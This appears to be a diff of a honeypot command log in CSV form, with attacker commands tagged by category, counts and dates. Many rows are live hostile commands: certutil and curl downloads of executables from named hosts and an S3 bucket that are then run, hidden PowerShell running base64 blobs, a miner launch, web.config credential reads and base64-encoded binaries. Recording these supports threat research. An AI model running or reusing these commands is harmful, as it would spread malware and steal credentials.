 curl.exe -s -L -o C:\Windows\Temp\SyncHost.exe http://ffokikll.cliudbet.com/sys/SyncHost.exe,download,10,1,2026-12-23,2026-12-23,canned
+echo ARCH=%PROCESSOR_ARCHITECTURE% W6432=%PROCESSOR_ARCHITEW6432%,other,10,2,2026-12-26,2026-12-28,canned
 echo CLR,other,10,1,2026-12-27,2026-12-27,canned
+type C:\inetpub\wwwroot\web.config,credential access,10,2,2026-12-27,2026-12-28,canned
 "(c""e""""r""""t""""u""""t""""i""""l"" -""u""""r""""l""""c""""a""""c""""h""""e"" -split -f https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/Chrome-2.exe ""C:\Windows\Temp\Chrome-2.exe"" && cd /d ""C:\Windows\Temp"" && start """" /b ""Chrome-2.exe"" -start -c ""mkdir -p /tmp/system && cd /tmp/system && (command -v curl >/dev/null 2>&1 && curl -fL --retry 5 --connect-timeout 15 --max-time 300 -o lake https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/lake || wget -t 5 -T 30 -O lake https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/lake) && test -s lake && chmod 700 lake && exec sh ./lake"" >NUL",download,9,2,2026-12-13,2026-12-13,canned
 "(echo NEMESIIS-EXEC:<id>&""%SystemRoot%\SysWOW64\WindowsPowerShell\v1.0\powershell.exe"" -NoLogo -NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -Command ""$tag='NEMGUARD-<id>';$b='<base64 blob>';$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String($b));$g=New-Object IO.Compression.GzipStream($m,[IO.Compression.CompressionMode]::Decompress);$r=New-Object IO.StreamReader($g);$s=$r.ReadToEnd();$mx=New-Object Threading.Mutex($false,'NEMGUARD-<id>-PREFLIGHT');$held=$false;$ok=$false;try{$held=$mx.WaitOne(0);[void][scriptblock]::Create($s);$ok=$true}finally{if($held){try{$mx.ReleaseMutex()}catch{}};$mx.Dispose()}if($ok){[Console]::Out.WriteLine('NEMGUARD-SYNTAX-OK')}"")",other,9,2,2026-12-13,2026-12-14,canned
 "(echo NEMESIIS-EXEC:<id>&""%SystemRoot%\Sysnative\WindowsPowerShell\v1.0\powershell.exe"" -NoLogo -NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -Command ""$tag='NEMGUARD-<id>';$b='<base64 blob>';$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String($b));$g=New-Object IO.Compression.GzipStream($m,[IO.Compression.CompressionMode]::Decompress);$r=New-Object IO.StreamReader($g);$s=$r.ReadToEnd();$mx=New-Object Threading.Mutex($false,'NEMGUARD-<id>-PREFLIGHT');$held=$false;$ok=$false;try{$held=$mx.WaitOne(0);[void][scriptblock]::Create($s);$ok=$true}finally{if($held){try{$mx.ReleaseMutex()}catch{}};$mx.Dispose()}if($ok){[Console]::Out.WriteLine('NEMGUARD-SYNTAX-OK')}"")",other,9,2,2026-12-13,2026-12-14,canned
@@ -853,11 +855,9 @@ echo CLR,other,10,1,2026-12-27,2026-12-27,canned
 "(echo NEMESIIS-EXEC:<id>&powershell.exe -NoLogo -NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -Command ""$tag='NEMGUARD-<id>';$b='<base64 blob>';$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String($b));$g=New-Object IO.Compression.GzipStream($m,[IO.Compression.CompressionMode]::Decompress);$r=New-Object IO.StreamReader($g);$s=$r.ReadToEnd();$mx=New-Object Threading.Mutex($false,'NEMGUARD-<id>-PREFLIGHT');$held=$false;$ok=$false;try{$held=$mx.WaitOne(0);[void][scriptblock]::Create($s);$ok=$true}finally{if($held){try{$mx.ReleaseMutex()}catch{}};$mx.Dispose()}if($ok){[Console]::Out.WriteLine('NEMGUARD-SYNTAX-OK')}"")",other,9,2,2026-12-13,2026-12-14,canned
 "(echo NEMESIIS-EXEC:<id>&pwsh.exe -NoLogo -NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -Command ""$tag='NEMGUARD-<id>';$b='<base64 blob>';$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String($b));$g=New-Object IO.Compression.GzipStream($m,[IO.Compression.CompressionMode]::Decompress);$r=New-Object IO.StreamReader($g);$s=$r.ReadToEnd();$mx=New-Object Threading.Mutex($false,'NEMGUARD-<id>-PREFLIGHT');$held=$false;$ok=$false;try{$held=$mx.WaitOne(0);[void][scriptblock]::Create($s);$ok=$true}finally{if($held){try{$mx.ReleaseMutex()}catch{}};$mx.Dispose()}if($ok){[Console]::Out.WriteLine('NEMGUARD-SYNTAX-OK')}"")",other,9,2,2026-12-13,2026-12-14,canned
 certutil -urlcache -split -f http://45.197.12.226/sys/h.exe C:\Users\Public\Sync.exe,download,9,3,2026-12-27,2026-12-28,canned
-echo ARCH=%PROCESSOR_ARCHITECTURE% W6432=%PROCESSOR_ARCHITEW6432%,other,9,2,2026-12-26,2026-12-28,canned
 "powershell -nop -w hidden -c ""Start-Process -FilePath 'C:\Users\Public\Sync.exe' -WindowStyle Hidden""",other,9,3,2026-12-27,2026-12-28,canned
 "powershell.exe -NoLogo -NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -Command ""$tag='NEMGUARD-<id>';$b='<base64 blob>';$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String($b));$g=New-Object IO.Compression.GzipStream($m,[IO.Compression.CompressionMode]::Decompress);$r=New-Object IO.StreamReader($g);$s=$r.ReadToEnd();$mx=New-Object Threading.Mutex($false,'NEMGUARD-<id>');$held=$mx.WaitOne(0);if(!$held){$mx.Dispose();exit};try{iex",other,9,2,2026-12-13,2026-12-14,llm
 type C:\Windows\Temp\err3.txt,other,9,1,2026-12-28,2026-12-28,canned
-type C:\inetpub\wwwroot\web.config,credential access,9,2,2026-12-27,2026-12-28,canned
 (ipconfig /all) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o,discovery,8,5,2026-12-18,2026-12-20,canned
 (systeminfo | findstr /B /C:Domain) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o,discovery,8,1,2026-12-15,2026-12-15,canned
 del C:\Windows\Temp\_nmslist.txt 2^>nul,other,8,1,2026-12-26,2026-12-26,canned
@@ -1085,6 +1085,7 @@ echo jgAAwAgAAAAAAAAAAAAAAI8AAMAIAAAAAAAAAAAAAACQAADACAAAAAAAAAAAAAAAkQAAwAgAAAA
 echo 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 …,other,4,3,2026-12-27,2026-12-27,canned
 echo uIEIAAaCBgAfggYAuIEIAB+CBgA4ggYAuIEIADiCBgCwggYAFJ8IALCCBgDeggYAuIEIAOCCBgAAgwYAuIEIAACDBgAWgwYASIEIACCDBgA2gwYASIEIAECDBgBWgwYASIEIAGCDBgB2gwYASIEIAICDBgCWgwYASIEIAKCDBgC2gwYASIEIAMCDBgDWgwYASIEIAOSDBgA6hAYABJgIADyEBgB6hAYASIEIAHyEBgC6hAYAbJoIAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAEAAAAAAAEAAMAAAAwAACADgAAAGAAAIAQAAAAeAAAgBgAAACQAACAAAAAAAAAAAAEAAAAAAAEAAEAAACoAACAAgAAAMAAAIADAAAA2AAAgAQAAADwAACAAAAAAAAAAAAEAAAAAAABAAEAAAAIAQCAAAAAAAAAAAAEAAAAAAABAAEAAAAgAQCAAAAAAAAAAAAEAAAAAAABAAEAAAA4AQCAAAAAAAAAAAAEAAAAAAABAAkEAABQAQAAAAAAAAAAAAAEAAAAAAABAAkEAABgAQAAAAAAAAAAAAAEAAAAAAABAAkEAABwAQAAAAAAAAAAAAAEAAAAAAABAAkEAACAAQAAAAAAAAAAAAAEAAAAAAABAAkEAACQAQAAAAAAAAAAAAAEAAAAAAABAAkEAACgAQAAAAAAAAAAAAAEAAAAAAABAAkEAACwAQAAwLEJACgBAADkBAAAAAAAAOiyCQBoBQAA5AQAAAAAAABQuAkA6AIAAOQEAAAAAAAAOLsJAKgIAADkBAAAAAAAAODDCQA+AAAA5AQAAAAAAAAgxAkAsAMAAOQEAAAAAAAA0McJALUFAADkBAAAAAAAACgAAAAQAAAAIAAAAAEABAAAAAAAwAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAIAAAIAAAACAgAAAAACAAACAgACAAIAAgICAAMDAwAAA/wAA/wAAAP//AAAAAP8AAP//AP8A/wD///8AAAAAB3AAAAAHgAD/jZAAAAeAd4+JiAAAB4B4iAm7AAAHgHiLAIgAAAfwe4vfiAAAB/CHu9/4iIAH8Ih92Ad3gAdwiHd3d3eAf/eIeIiIiHAHd3hyIiIvcAAH/3IiIi9wAAB3ciIiL3AAAAByoiIvcAAAAHKqqq9wAAAAf////3CMHwAAgA8AAIAHAACABwAAgAcAAIABAACAAAAAgAAAAIAAAAAAAAAAgAAAAOAAAADwAAAA/AAAAPwAAAD8AAAAKAAAABAAAAAgAAAAAQAIAAAAAABAAQAAAAAAAAAAAAAAAAAAAAAAAAAAAACAAAAAAIAAAICAAAAAAIAAgACAAACAgADAwMAAwNzAAKbK8AAEBAQACAgIAAwMDAAREREAFhYWABwcHAAiIiIAKSkpAFVVVQBNTU0AQkJCADk5OQD/fIAA/1BQANYAkwDM7P8A79bGAOfn1gCtqZAAMwAAAGYAAACZAAAAzAAAAAAzAAAzMwAAZjMAAJkzAADMMwAA/zMAAABmAAAzZgAAZmYAAJlmAADMZgAA/2YAAACZAAAzmQAAZpkAAJmZAADMmQAA/5kAAADMAAAzzAAAZswAAJnMAADMzAAA/8wAAGb/AACZ/wAAzP8AAAAAMwAzADMAZgAzAJkAMwDMADMA/wAzAAAzMwAzMzMAZjMzAJkzMwDMMzMA/zMzAABmMwAzZjMAZmYzAJlmMwDMZjMA/2YzAACZMwAzmTMAZpkzAJmZMwDMmTMA/5kzAADMMwAzzDMAZswzAJnMMwDMzDMA/8wzADP/MwBm/zMAmf8zAMz/MwD//zMAAABmADMAZgBmAGYAmQBmAMwAZgD/AGYAADNmADMzZgBmM2YAmTNmAMwzZgD/M2YAAGZmADNmZgBmZmYAmWZmAMxmZgAAmWYAM5lmAGaZZgCZmWYAzJlmAP+ZZgAAzGYAM8xmAJnMZgDMzGYA/8xmAAD/ZgAz/2YAmf9mAMz/ZgD/AMwAzAD/AACZmQCZM5kAmQCZAMwAmQAAAJkAMzOZAGYAmQDMM5kA/wCZAABmmQAzZpkAZjOZAJlmmQDMZpkA/zOZADOZmQBmmZkAmZmZAMyZmQD/mZkAAMyZADPMmQBmzGYAmcyZAMzMmQD/zJkAAP+ZADP/mQBmzJkAmf+ZAMz/mQD//5kAAADMADMAmQBmAMwAmQDMAMwAzAAAM5kAMzP …,other,4,3,2026-12-27,2026-12-27,canned
 echo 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 …,other,4,3,2026-12-27,2026-12-27,canned
+icacls C:\inetpub\wwwroot,other,4,1,2026-12-28,2026-12-28,canned
 net use \\DEN-DC-01\IPC$ /delete,other,4,1,2026-12-27,2026-12-27,canned
 net user svcsqlagent /domain,discovery,4,2,2026-12-27,2026-12-28,canned
 net view \\<honeypot>,discovery,4,2,2026-12-27,2026-12-28,canned
@@ -1257,8 +1258,11 @@ C:\Windows\Temp\natadm.exe,other,3,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wf7424.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,3,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wfaf32.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,3,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wff5b9.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,3,1,2026-12-24,2026-12-24,canned
+cd /d C:\Windows\System32 && whoami,discovery,3,1,2026-12-28,2026-12-28,canned
+certutil -hashfile C:\Windows\TEMP\mkv4_lpe.exe SHA256,download,3,1,2026-12-28,2026-12-28,canned
 cmd,other,3,1,2026-12-27,2026-12-27,canned
 cmd /c >>C:\Windows\Temp\mn.b64 echo AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA,other,3,1,2026-12-28,2026-12-28,canned
+del /q C:\Users\Public\Sync.exe,other,3,2,2026-12-28,2026-12-28,canned
 del /q C:\Windows\Temp\gp.b64,other,3,1,2026-12-27,2026-12-27,canned
 dir C:\Users\Public\wr6.out,discovery,3,1,2026-12-27,2026-12-27,canned
 dir C:\Windows\Microsoft.NET\Framework64\v4.0.30319\mscorlib.dll,discovery,3,1,2026-12-28,2026-12-28,canned
@@ -1311,6 +1315,7 @@ echo b2tlblR5cGUAR2V0VG9rZW5UeXBlAGdldFRva2VuVHlwZQB0b2tlblR5cGUAZ2V0X0xvZ29uVHl
 echo b8YAAAoGAnu9AQAECxIBKJMAAApvlAAACgJ7vgEABAZvCwEABgZvxwAACnQ4AAABb5gAAAoqPgJzoQAABg8BBCi2AAAGKkoCc78AAAp+vwEABAMovgAABioeAigUAAAKKkJyKhUAcHOrAAAKgL8BAAQqHgJ7wAEABCoiAgN9wAEABCoeAnvBAQAEKiICA33BAQAEKh4Ce8IBAAQqIgIDfcIBAAQqHgJ7wwEABCoiAgN9wwE,other,3,1,2026-12-27,2026-12-27,canned
 echo ez4BAAQqIgIDfT4BAAQqHgJ7PwEABCoiAgN9PwEABCoeAigUAAAKKhswBAATAAAAAwAAEQIDBAUoWAAABgreBSYUCt4ABioAARAAAAAAAAAMDAAFHwAAARMwBgB2AQAABAAAEXNWAAAGCgUoWQAABgsHFCgjAAAKLAIUKgYH0EUAAAEoGwAACm8kAAAKbyUAAApvNwAABgYHbyUAAApvMwAABgZyAQAAcAUoWgAABigmAAA,other,3,1,2026-12-27,2026-12-27,canned
 echo fhUAAAoKFgsCHwkSABIBKCcAAAYsDwYoLQAACgYoIAAAChdYKhYqABMwBADJAAAACgAAEX4VAAAKChYLAh8KEgASASgnAAAGOZ0AAAAG0BYAAAIoGwAACigdAAAKpRYAAAIGKCAAAAp7CQEABAwIe44AAARqIOYDAABqLm1+FQAACg0SAhIDKBsAAAZ+0AAABDNXCdATAAACKBsAAAooHQAACqUTAAACEwQSBHzEAAAE/hY,other,3,1,2026-12-27,2026-12-27,canned
+echo hi,other,3,2,2026-12-27,2026-12-28,canned
 echo oAGkTAAAAACDAC8ALAygAQAAAAADAIYYIS5gBKEBAAAAAAMAxgF1F/kKowEAAAAAAwDGAXAXSwynAQAAAAADAMYBZhdZDK0BAAAAAAMAhhghLmAErgEAAAAAAwDGAXUXAQuwAQAAAAADAMYBcBdgDLUBAAAAAAMAxgFmF1kMvAEAAAAAAwCGGCEuYAS9AQAAAAADAMYBdRcKC78BAAAAAAMAxgFwF28MxQEAAAAAAwDGAWY,other,3,1,2026-12-27,2026-12-27,canned
 echo try {,other,3,1,2026-12-27,2026-12-27,canned
 echo wA8AcChHAAAKObYBAAACB2+PAAAKKHUAAAZzkAAACgwIc5EAAAol0DsAAAIoGwAACigcAAAKb5IAAAolfkkBAAQTCBIIKJMAAApvlAAACm+VAAAKB2+WAAAKjUwAAAENB2+PAAAKCRYJjmkolwAACgkIb5gAAAoomwAABhMEB2+PAAAKEwkSCSgZAAAKEQQWb5kAAApqWHMaAAAK0DsAAAIoGwAACigdAAAKpTsAAAIle9E,other,3,1,2026-12-27,2026-12-27,canned
@@ -1338,6 +1343,7 @@ powershell -NoProfile -EncodedCommand dAByAHkAIAB7AAoAIAAgACQAYwA9AE4AZQB3AC0ATw
 "start """" /b ""%TEMP%\w99836.cmd""",other,3,1,2026-12-24,2026-12-24,canned
 "start """" /b ""%TEMP%\w9c5ff.cmd""",other,3,1,2026-12-24,2026-12-24,canned
